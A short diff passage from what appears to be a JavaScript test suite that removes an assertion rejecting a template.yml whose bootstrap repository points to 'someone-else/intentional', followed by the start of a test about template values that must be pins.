-            '.data.intentional.bootstrap_repository = "someone-else/intentional"',
-          ),
-        ),
-      /template\.yml bootstraps Intentional from someone-else\/intentional/,
-    );
   });
 
   test("leave no value template.yml declares that is neither a pin nor named as not one", () => {
